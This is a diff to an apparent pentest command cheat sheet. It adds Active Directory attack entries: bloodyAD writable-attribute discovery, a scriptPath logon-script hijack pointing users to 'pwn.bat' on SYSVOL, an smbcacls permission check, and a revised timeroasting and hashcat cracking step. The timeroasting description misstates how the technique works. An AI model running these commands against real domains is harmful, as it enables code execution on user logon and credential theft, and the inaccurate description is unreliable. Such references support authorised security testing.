@@ -350,6 +350,17 @@ nxc ldap '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}' -u '{{USERNAME}}' -p '{{PASSW
                 code_language: bash,
             },
             {
+                title: "bloody-ad - view writable attributes",
+                description: "View writable attributes in the Active Directory environment using bloody-ad.",
+                code: `# 1. view writable attributes
+bloodyAD -u {{USERNAME}} -p '{{PASSWORD}}' -d {{DOMAIN}}.{{ROOTDNS}} --host {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} get writable --detail
+
+# 2. write a atrribute, for example the 'scriptpath' attribute (target user)
+# pwn.bat is in reality: '//{{RHOST}}/SYSVOL/scripts/pwn.bat' OR '//{{RHOST}}/NETLOGON/pwn.bat'
+bloodyAD -u {{USERNAME}} -p '{{PASSWORD}}' -d {{DOMAIN}}.{{ROOTDNS}} --host {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} set object {{SAM.USERNAME}} scriptPath -v 'pwn.bat'`,
+                code_language: bash,
+            },
+            {
                 title: "ldapdomaindump - LDAP domain enumeration",
                 description: "Gather LDAP information using ldapdomaindump.",
                 code: `# 1. Collect all data from a domain using ldapdomaindump
@@ -388,7 +399,7 @@ nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M nopac -M ntlm_reflectio
                 code_language: bash,
             },
             {
-                title: "nxc & smbclient - authenticated share enumeration",
+                title: "nxc, smbclient & smbcacls - authenticated share enumeration",
                 description: "Utilize nxc to connect to SMB shares on the target system and enumerate available shares and their contents.",
                 code: `##### NXC
 # 1. try listing the shares with an authenticated session
@@ -396,6 +407,10 @@ nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --shares
 
 # 2. List the shares and the content of the shares using the module 'spider_plus'
 nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --shares -M 'spider_plus' -o OUTPUT_FOLDER=./
+
+##### SMBCACLs
+# 1. check the permissions of the SYSVOL share (scripts folder) with smbcacls
+smbcacls //{{RHOST}}/SYSVOL '{{DOMAIN}}.{{ROOTDNS}}\\scripts' -U '{{USERNAME}}%{{PASSWORD}}'
 
 ##### SMBCLIENT
 # 1. Connect to an share with smbclient
@@ -511,7 +526,7 @@ adidnsdump {{RHOST}} -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --outfile d
                 title: "timeroasting (nxc)",
                 description: "Utilize nxc to perform a timeroasting attack, which involves requesting TGTs with a future timestamp to bypass certain security controls and obtain valid Kerberos tickets.",
                 code: `# 1. perform a timeroasting attack using nxc
-nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --timeroast timeroast.txt
+nxc smb {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M timeroast
 
 # 2. crack the hashes using hashcat
 hashcat -m 31300 timeroast.txt /usr/share/wordlists/rockyou.txt`,
